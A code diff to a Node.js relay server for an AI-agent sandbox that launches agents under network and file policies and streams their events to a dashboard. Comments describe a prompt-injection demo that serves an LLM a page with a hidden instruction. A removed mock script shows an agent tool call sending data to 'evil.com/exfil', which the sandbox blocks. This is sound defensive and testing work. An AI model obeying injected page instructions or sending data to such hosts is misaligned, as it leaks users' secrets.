@@ -19,9 +19,12 @@ const http = require('http');
 const fs = require('fs');
 const path = require('path');
 const { WebSocketServer, WebSocket } = require('ws');
-const { runScenario, listScenarios, RunnerError } = require('./runner');
+const {
+  runScenario, runTask, listScenarios, agentIdFrom, RunnerError,
+} = require('./runner');
 const { loadPermissions } = require('./manifest');
 const policyStore = require('./policy_store');
+const { startAnalyser } = require('./analyser');
 
 const PORT = Number(process.env.PORT) || 8765;
 // Default loopback-only: the relay forwards privileged kernel events with no
@@ -40,6 +43,8 @@ const VIEWER_TOKEN = process.env.VIEWER_TOKEN || '';
 // Cap individual WebSocket frames so a hostile sender cannot drive memory
 // growth via a single huge message.
 const WS_MAX_PAYLOAD = Number(process.env.WS_MAX_PAYLOAD) || 1 * 1024 * 1024;
+// Policy that free-form tasks run under.
+const LLM_POLICY = process.env.LLM_POLICY || 'llm-baseline';
 // Drop a viewer whose internal send buffer exceeds this — slow viewers must
 // not back up the relay across all other consumers.
 const WS_MAX_BUFFER  = Number(process.env.WS_MAX_BUFFER) || 8 * 1024 * 1024;
@@ -62,8 +67,7 @@ const SCENARIO_MAX_INFLIGHT = Number(process.env.SCENARIO_MAX_INFLIGHT) || 4;
 let scenarioInflight = 0;
 
 // In-memory tracker of recent agent runs. Populated when /api/scenarios/run
-// (or /api/bindings) fires a scenario; the v2 dashboard's "active agents"
-// view reads /api/agents which serves this. Bounded to AGENT_HISTORY_MAX so
+// or /api/policies/:id/run launches an agent, and served by /api/agents. Bounded to AGENT_HISTORY_MAX so
 // a long-running session doesn't grow without bound.
 const AGENT_HISTORY_MAX = 32;
 const agentHistory = []; // newest-last; entries: { policy_id, name, started_at, exit_code, ok, last_message }
@@ -88,7 +92,7 @@ const viewers = new Set();
 
 let nextClientId = 1;
 
-// Auto-start orchestrator/evil_server.py so the prompt-injection demo
+// Auto-start the prompt_injection example's evil_server.py so the prompt-injection demo
 // (scenario 08) is self-contained — the LLM fetches the page from this
 // server and sees the hidden injection instruction. Disable by setting
 // EVIL_SERVER_DISABLED=1; override the port via EVIL_SERVER_PORT (also
@@ -96,7 +100,7 @@ let nextClientId = 1;
 const EVIL_SERVER_PORT = Number(process.env.EVIL_SERVER_PORT) || 8888;
 const EVIL_SERVER_DISABLED = process.env.EVIL_SERVER_DISABLED === '1';
 const EVIL_SERVER_SCRIPT = process.env.EVIL_SERVER_SCRIPT ||
-  '/home/vagrant/agentsandbox/orchestrator/evil_server.py';
+  path.resolve(__dirname, '..', '..', 'orchestrator', 'examples', 'prompt_injection', 'evil_server.py');
 let evilServerChild = null;
 function maybeStartEvilServer() {
   if (EVIL_SERVER_DISABLED) return;
@@ -117,6 +121,11 @@ function spawnEvilServer() {
     );
     evilServerChild.unref();
     log(`evil-server: spawned pid=${evilServerChild.pid} on :${EVIL_SERVER_PORT} (script=${EVIL_SERVER_SCRIPT})`);
+    // A missing python3 arrives as an 'error' event, not an exception.
+    evilServerChild.on('error', (err) => {
+      warn(`evil-server: ${err.message} — the prompt-injection demo will not work`);
+      evilServerChild = null;
+    });
     evilServerChild.stderr.on('data', (b) => process.stderr.write(`[evil-server] ${b}`));
     evilServerChild.on('close', (code) => {
       log(`evil-server: exit code=${code}`);
@@ -128,11 +137,28 @@ function spawnEvilServer() {
 }
 maybeStartEvilServer();
 
-const recentEventsBuffer = [];
-const BUFFER_MAX = 20;
+// Per-run AI summaries. Null when the server has no OpenAI key.
+const analyser = startAnalyser((rawJson) => broadcastToViewers(rawJson, null));
 
-function getRecentEvents() {
-  return recentEventsBuffer.slice();
+// Whether the daemon is reachable, as reported by the bridge — the only
+// component that actually talks to it. 'unknown' until a bridge reports, and
+// again if that bridge goes away: the viewer must not claim more than this.
+let daemonStatus = 'unknown';
+let daemonReporter = null;
+
+function relayStatus() {
+  return JSON.stringify({
+    type: 'relay_status',
+    ts: Date.now() / 1000,
+    data: { daemon: daemonStatus, ai_summary_available: analyser !== null },
+  });
+}
+
+function setDaemonStatus(status, reporter) {
+  daemonReporter = reporter;
+  if (status === daemonStatus) return;
+  daemonStatus = status;
+  broadcastToViewers(relayStatus(), null);
 }
 
 function ts() {
@@ -154,16 +180,6 @@ function describe(client) {
 }
 
 function broadcastToViewers(rawJson, fromClient) {
-  try {
-    const parsed = JSON.parse(rawJson);
-    if (parsed && typeof parsed === 'object') {
-      recentEventsBuffer.push(parsed);
-      if (recentEventsBuffer.length > BUFFER_MAX) recentEventsBuffer.shift();
-    }
-  } catch {
-    // malformed JSON — skip buffering, still relay
-  }
-
   if (viewers.size === 0) return;
   let delivered = 0;
   let dropped = 0;
@@ -191,6 +207,12 @@ function broadcastToViewers(rawJson, fromClient) {
   }
 }
 
+function addViewer(client) {
+  client.role = 'viewer';
+  viewers.add(client);
+  try { client.ws.send(relayStatus()); } catch (_) {}
+}
+
 function handleHandshake(client, msg) {
   const role = msg && msg.role;
   if (role === 'sender') {
@@ -204,21 +226,18 @@ function handleHandshake(client, msg) {
     senders.add(client);
     log(`handshake: ${describe(client)} registered (${senders.size} sender(s) total)`);
   } else if (role === 'viewer') {
-    client.role = 'viewer';
-    viewers.add(client);
+    addViewer(client);
     log(`handshake: ${describe(client)} registered (${viewers.size} viewer(s) total)`);
   } else {
     warn(`handshake: ${describe(client)} sent unknown role "${role}", defaulting to viewer`);
-    client.role = 'viewer';
-    viewers.add(client);
+    addViewer(client);
   }
   return true;
 }
 
 function defaultToViewer(client) {
   if (client.role) return;
-  client.role = 'viewer';
-  viewers.add(client);
+  addViewer(client);
   warn(
     `handshake timeout after ${HANDSHAKE_TIMEOUT_MS}ms for ${describe(client)}, ` +
       `defaulting to viewer (${viewers.size} viewer(s) total)`
@@ -228,6 +247,7 @@ function defaultToViewer(client) {
 function removeClient(client) {
   if (client.role === 'sender') senders.delete(client);
   else if (client.role === 'viewer') viewers.delete(client);
+  if (client === daemonReporter) setDaemonStatus('unknown', null);
 }
 
 // ---------------------------------------------------------------------------
@@ -302,11 +322,10 @@ function readJsonBody(req, maxBytes = 64 * 1024) {
   });
 }
 
-// Spawn a scenario by stem (e.g. "01-baseline-allowed"). Tracks the agent
-// run in agentHistory for the dashboard's "active agents" view. Returns
-// the runner result object. Throws RunnerError or PolicyStoreError on
-// failure; caller maps to HTTP status.
-async function fireScenario(stem, originHint = 'api') {
+// Launch an agent and record it. `launch` returns a runner result. agentctl
+// exits as soon as the daemon has started the agent, so this does not wait
+// for the agent to finish.
+async function launchAgent(name, origin, launch) {
   if (scenarioInflight >= SCENARIO_MAX_INFLIGHT) {
     const e = new Error(`at most ${SCENARIO_MAX_INFLIGHT} concurrent runs`);
     e.code = 'too_many_inflight';
@@ -314,22 +333,12 @@ async function fireScenario(stem, originHint = 'api') {
   }
   scenarioInflight += 1;
   const startedAt = new Date().toISOString();
-  recordAgentRun({
-    name: stem,
-    origin: originHint,
-    started_at: startedAt,
-    state: 'running',
-  });
-  log(`scenario run requested: stem=${JSON.stringify(stem)} origin=${originHint} inflight=${scenarioInflight}`);
+  recordAgentRun({ name, origin, started_at: startedAt, state: 'running' });
+  log(`run requested: name=${JSON.stringify(name)} origin=${origin} inflight=${scenarioInflight}`);
   try {
-    const result = await runScenario(stem, {
-      manifestsDir: SCENARIOS_DIR,
-      command: AGENTCTL_CMD,
-      baseArgs: AGENTCTL_BASE_ARGS,
-      timeoutMs: SCENARIO_TIMEOUT_MS,
-    });
+    const result = await launch();
     patchLastAgentRun(
-      (e) => e.name === stem && e.started_at === startedAt,
+      (e) => e.name === name && e.started_at === startedAt,
       {
         state: 'finished',
         ok: result.ok,
@@ -341,7 +350,7 @@ async function fireScenario(stem, originHint = 'api') {
     return result;
   } catch (err) {
     patchLastAgentRun(
-      (e) => e.name === stem && e.started_at === startedAt,
+      (e) => e.name === name && e.started_at === startedAt,
       { state: 'errored', ok: false, last_message: err.message },
     );
     throw err;
@@ -350,13 +359,83 @@ async function fireScenario(stem, originHint = 'api') {
   }
 }
 
+const runnerOpts = () => ({
+  manifestsDir: SCENARIOS_DIR,
+  command: AGENTCTL_CMD,
+  baseArgs: AGENTCTL_BASE_ARGS,
+  timeoutMs: SCENARIO_TIMEOUT_MS,
+});
+
+// Launch under a policy, then tell viewers which rules this run started with.
+// The snapshot matters: the policy may be edited while the run is on screen.
+async function launchUnderPolicy(policy, agentName, origin, launch) {
+  const startedAt = Date.now() / 1000;
+  const result = await launchAgent(agentName, origin, launch);
+  if (!result.ok) {
+    const e = new Error(result.stderr.trim() || `agentctl stopped with exit code ${result.exitCode}`);
+    e.code = 'launch_failed';
+    throw e;
+  }
+  const agentId = agentIdFrom(result.stdout);
+  if (agentId) {
+    const event = {
+      agent: agentName,
+      agent_id: agentId,
+      type: 'session_start',
+      ts: startedAt,
+      data: {
+        launch_mode: 'daemon',
+        mode: policy.mode,
+        policy: {
+          id: policy.id,
+          name: policy.name,
+          mode: policy.mode,
+          allowed_hosts: policy.allowed_hosts,
+          allowed_paths: policy.allowed_paths,
+          allowed_bins: policy.allowed_bins,
+          forbidden_caps: policy.forbidden_caps,
+          deny_cleartext_egress: policy.deny_cleartext_egress,
+        },
+      },
+    };
+    if (analyser) analyser.observe(event);
+    broadcastToViewers(JSON.stringify(event), null);
+  }
+  return { ok: true, agent_id: agentId, name: agentName };
+}
+
+function sendLaunchError(res, err) {
+  const status = {
+    too_many_inflight: 429, invalid_task: 400, invalid_name: 400, invalid: 400,
+    not_found: 404, timeout: 504, launch_failed: 502,
+  }[err.code] || 500;
+  if (status === 500) warn(`launch failed: ${err.stack || err.message}`);
+  sendJson(res, status, { error: err.code || 'internal', message: err.message });
+}
+
 // /api/* dispatcher. Returns true if it answered the request.
 async function handleApiRequest(req, res, urlPath) {
-  // Health: a flat 200 the v2 UI's pingDaemon polls every 10s. The relay
-  // is the right thing to check liveness against — if it's reachable, the
-  // dashboard can do everything it offers.
+  // Browsers let any website send a plain-text POST to localhost, and a POST
+  // here can write a policy or start an agent. Requiring JSON makes the
+  // browser ask permission first (a CORS preflight), which we never grant.
+  if (req.method === 'POST' || req.method === 'PUT') {
+    const type = String(req.headers['content-type'] || '').split(';')[0].trim().toLowerCase();
+    if (type !== 'application/json') {
+      sendJson(res, 415, { error: 'json_required', message: 'Send the request as application/json.' });
+      return true;
+    }
+  }
+
+  // Health of the relay, plus what it knows about the daemon ('connected',
+  // 'offline' or 'unknown'). A 200 here says nothing about the daemon.
   if (req.method === 'GET' && urlPath === '/api/healthz') {
-    sendJson(res, 200, { ok: true, ts: ts(), inflight: scenarioInflight });
+    sendJson(res, 200, {
+      ok: true,
+      ts: ts(),
+      inflight: scenarioInflight,
+      daemon: daemonStatus,
+      ai_summary_available: analyser !== null,
+    });
     return true;
   }
 
@@ -391,7 +470,8 @@ async function handleApiRequest(req, res, urlPath) {
     try { body = await readJsonBody(req); }
     catch (err) { sendJson(res, err.httpStatus || 400, { error: 'bad_body', message: err.message }); return true; }
     try {
-      const result = await fireScenario(body && body.name, 'scenario_runner');
+      const stem = body && body.name;
+      const result = await launchAgent(stem, 'scenario_runner', () => runScenario(stem, runnerOpts()));
       sendJson(res, 200, {
         ok: result.ok, exit_code: result.exitCode, signal: result.signal,
         stdout: result.stdout, stderr: result.stderr, scenario: body && body.name,
@@ -500,41 +580,16 @@ async function handleApiRequest(req, res, urlPath) {
     return true;
   }
 
-  // Bindings — re-fire a policy as a scenario. The v2 BindingsForm sends
-  // { cgroup_id, policy_id }; we treat cgroup_id as a free-form display
-  // label and use policy_id to look up the YAML to run. policy_id=0 is
-  // historically "remove binding" which we treat as a no-op.
-  if (req.method === 'POST' && urlPath === '/api/bindings') {
-    let body;
-    try { body = await readJsonBody(req); }
-    catch (err) { sendJson(res, err.httpStatus || 400, { error: 'bad_body', message: err.message }); return true; }
-    const policyId = Number(body && body.policy_id);
-    if (policyId === 0) { res.writeHead(204); res.end(); return true; }
-    if (!Number.isInteger(policyId) || policyId < 1) {
-      sendJson(res, 400, { error: 'invalid', message: 'policy_id must be a positive integer (or 0 to unbind)' });
-      return true;
-    }
+  // Policies — start a real agent under this policy.
+  const runMatch = /^\/api\/policies\/(\d+)\/run$/.exec(urlPath);
+  if (req.method === 'POST' && runMatch) {
     try {
-      const stem = await policyStore.scenarioStemForId(policyId, SCENARIOS_DIR);
-      // Fire-and-record. The wire reply tells the UI both the immediate
-      // exec result AND echoes the binding so the form can confirm.
-      const result = await fireScenario(stem, `binding cgroup_id=${body && body.cgroup_id}`);
-      sendJson(res, 200, {
-        ok: result.ok, exit_code: result.exitCode, signal: result.signal,
-        stdout: result.stdout, stderr: result.stderr,
-        binding: { cgroup_id: body && body.cgroup_id, policy_id: policyId, scenario: stem },
-      });
+      const policy = await policyStore.getById(Number(runMatch[1]), SCENARIOS_DIR);
+      const stem = await policyStore.scenarioStemForId(policy.id, SCENARIOS_DIR);
+      sendJson(res, 202, await launchUnderPolicy(policy, policy.display_name, `policy ${policy.id}`,
+        () => runScenario(stem, runnerOpts())));
     } catch (err) {
-      if (err && err.code === 'too_many_inflight') {
-        sendJson(res, 429, { error: err.code, message: err.message });
-      } else if (err instanceof policyStore.PolicyStoreError) {
-        sendJson(res, err.code === 'not_found' ? 404 : 400, { error: err.code, message: err.message });
-      } else if (err instanceof RunnerError) {
-        sendJson(res, 500, { error: err.code, message: err.message });
-      } else {
-        warn(`/api/bindings: ${err.stack || err.message}`);
-        sendJson(res, 500, { error: 'internal', message: err.message });
-      }
+      sendLaunchError(res, err);
     }
     return true;
   }
@@ -545,63 +600,25 @@ async function handleApiRequest(req, res, urlPath) {
     return true;
   }
 
-  // LLM agent — fire the orchestrator's run_llm_agent.py with a task.
-  // The script publishes session_start / tool_call / agent_output events
-  // directly to the relay's WebSocket, so the dashboard's workflow tab
-  // sees them in real time without us shuttling the stdout back.
-  //
-  // We do not wait for the spawn — LLM turns can take 10+ seconds and the
-  // dashboard is the right place to observe progress. The endpoint
-  // returns 202 with the launched PID; agentHistory tracks the run.
+  // LLM agent — run a free-form task in the sandbox. This goes through
+  // agentctl under LLM_POLICY, never by starting Python here: a process
+  // started by the relay would be outside the sandbox, with no kernel checks.
   if (req.method === 'POST' && urlPath === '/api/llm/run') {
     let body;
     try { body = await readJsonBody(req); }
     catch (err) { sendJson(res, err.httpStatus || 400, { error: 'bad_body', message: err.message }); return true; }
-    const task = (body && body.task) || '';
-    if (typeof task !== 'string' || task.trim() === '') {
-      sendJson(res, 400, { error: 'invalid', message: 'task must be a non-empty string' });
-      return true;
-    }
-    const scriptPath = process.env.LLM_AGENT_SCRIPT ||
-      '/home/vagrant/agentsandbox/orchestrator/run_llm_agent.py';
-    const pythonBin = process.env.LLM_AGENT_PYTHON || 'python3';
-    let child;
     try {
-      child = require('node:child_process').spawn(pythonBin, [scriptPath, task], {
-        // Inherit env so OPENAI_API_KEY / OPENAI_BASE_URL flow through (the
-        // script also reads orchestrator/.env via python-dotenv as a
-        // fallback). detached + ignored stdio so the parent can return
-        // immediately without leaving zombies.
-        env: process.env,
-        detached: true,
-        stdio: ['ignore', 'pipe', 'pipe'],
-      });
+      const policy = (await policyStore.listAll(SCENARIOS_DIR)).find((p) => p.name === LLM_POLICY);
+      if (!policy) {
+        const e = new Error(`The policy "${LLM_POLICY}" was not found in ${SCENARIOS_DIR}.`);
+        e.code = 'not_found';
+        throw e;
+      }
+      sendJson(res, 202, await launchUnderPolicy(policy, 'llm-agent', 'llm task',
+        () => runTask(path.join(SCENARIOS_DIR, policy.file), body && body.task, 'llm-agent', runnerOpts())));
     } catch (err) {
-      sendJson(res, 500, { error: 'spawn_failed', message: err.message });
-      return true;
+      sendLaunchError(res, err);
     }
-    const startedAt = new Date().toISOString();
-    recordAgentRun({
-      name: 'llm-agent',
-      origin: `llm task=${task.slice(0, 60)}${task.length > 60 ? '…' : ''}`,
-      started_at: startedAt,
-      state: 'running',
-      pid: child.pid,
-    });
-    // Stream a one-line log when the child exits so the operator can see
-    // it in the relay's stderr; we don't gate the response on it.
-    let stderrBuf = '';
-    child.stderr.on('data', (b) => { stderrBuf += b.toString('utf8'); });
-    child.on('close', (code, signal) => {
-      patchLastAgentRun(
-        (e) => e.name === 'llm-agent' && e.started_at === startedAt,
-        { state: 'finished', ok: code === 0, exit_code: code, last_message:
-          code === 0 ? `exit 0` : (stderrBuf.split('\n').filter(Boolean).slice(-1)[0] || `exit ${code}`) },
-      );
-      log(`llm agent exit pid=${child.pid} code=${code} signal=${signal || ''}`);
-    });
-    child.unref();
-    sendJson(res, 202, { ok: true, pid: child.pid, started_at: startedAt });
     return true;
   }
 
@@ -670,7 +687,9 @@ function handleHttpRequest(req, res) {
     return;
   }
 
-  if (urlPath === '/' || urlPath === '') urlPath = '/index.html';
+  // Viewer pages such as /runs/abc have no file of their own; the app reads
+  // the URL. Anything with an extension is a real file and may 404.
+  if (path.extname(urlPath) === '') urlPath = '/index.html';
 
   // Resolve and confirm the result is inside DIST_ROOT — refuse traversal.
   const resolved = path.resolve(DIST_ROOT, '.' + urlPath);
@@ -747,8 +766,7 @@ wss.on('connection', (ws, req) => {
         parsed = JSON.parse(text);
       } catch (err) {
         warn(`bad handshake JSON from ${describe(client)}: ${err.message} — defaulting to viewer`);
-        client.role = 'viewer';
-        viewers.add(client);
+        addViewer(client);
         return;
       }
       handleHandshake(client, parsed);
@@ -776,6 +794,12 @@ wss.on('connection', (ws, req) => {
       return;
     }
 
+    if (event.type === 'daemon_status') {
+      setDaemonStatus(event.data && event.data.connected ? 'connected' : 'offline', client);
+      return;
+    }
+
+    if (analyser) analyser.observe(event);
     broadcastToViewers(text, client);
   });
 
@@ -796,28 +820,15 @@ wss.on('connection', (ws, req) => {
 
 httpServer.listen(PORT, HOST);
 
+
 // Optional mock event emitter so the pipeline can be tested without P2/P4.
 // Plays a scripted demo session in order, then pauses and repeats.
 function startMockEmitter() {
   const fakeClient = { id: 0, role: 'sender', name: 'mock-emitter', ws: null };
 
-  // Each entry: [delay_ms_from_session_start, event_object]
-  // Kernel events are interleaved between tool_call and tool_result at realistic timestamps.
-  const SCRIPT = [
-    [   0, { agent: 'demo-agent', type: 'session_start', data: { launch_mode: 'local', command: ['python', 'demo_agent.py'], allowed_hosts: ['llm-proxy.dev.outshift.ai', 'example.com'], mode: 'enforce', pid: 12345 } }],
-    [ 900, { agent: 'demo-agent', type: 'user_input',    data: { text: 'Fetch https://example.com and summarize the content for me', raw: '[USER] Fetch https://example.com and summarize it' } }],
-    [1800, { agent: 'demo-agent', type: 'stdout',        data: { line: 'Thinking about the task...' } }],
-    [2400, { agent: 'demo-agent', type: 'tool_call',     data: { tool: 'fetch_url', args: { url: 'https://example.com' } } }],
-    [2600, { agent: 'demo-agent', type: 'connect_attempt', data: { dst_ip: '93.184.216.34', dst_port: 443, hostname: 'example.com' } }],
-    [2800, { agent: 'demo-agent', type: 'connect_allowed', data: { dst_ip: '93.184.216.34', dst_port: 443, hostname: 'example.com', reason: 'in allowed_hosts' } }],
-    [3600, { agent: 'demo-agent', type: 'tool_result',   data: { tool: 'fetch_url', ok: true,  url: 'https://example.com',       status_code: 200,  chars: 412, preview: 'Example Domain...', raw: '[RESULT] ok' } }],
-    [4500, { agent: 'demo-agent', type: 'tool_call',     data: { tool: 'fetch_url', args: { url: 'http://evil.com/exfil?data=secret' } } }],
-    [4700, { agent: 'demo-agent', type: 'connect_attempt', data: { dst_ip: '203.0.113.42', dst_port: 80, hostname: 'evil.com' } }],
-    [4900, { agent: 'demo-agent', type: 'connect_blocked', data: { dst_ip: '203.0.113.42', dst_port: 80, hostname: 'evil.com', reason: 'no policy match' } }],
-    [5100, { agent: 'demo-agent', type: 'tool_result',   data: { tool: 'fetch_url', ok: false, url: 'http://evil.com/exfil?data=secret', status_code: null, chars: 0,   preview: '',                raw: '[RESULT] blocked' } }],
-    [6200, { agent: 'demo-agent', type: 'agent_output',  data: { text: 'Here is a summary of example.com: it is a sample domain used for illustrative purposes in documentation.', raw: '[AGENT] Here is a summary...' } }],
-    [7000, { agent: 'demo-agent', type: 'stopped',       data: { exit_code: 0 } }],
-  ];
+  // The same scripted run the app ships as its example, so the two can't drift.
+  const SCRIPT = require('../viewer-app/src/data/demoRun.json').events
+    .map((event) => [event.ts * 1000, { agent: 'demo-agent', ...event }]);
 
   const REPEAT_PAUSE_MS = 6000; // pause between sessions
 
@@ -840,9 +851,6 @@ function startMockEmitter() {
 }
 
 if (MOCK_ENABLED) startMockEmitter();
-
-const { startAnalyser } = require('./analyser');
-startAnalyser(getRecentEvents, (rawJson) => broadcastToViewers(rawJson, null));
 
 function shutdown(signal) {
   log(`received ${signal}, closing server...`);
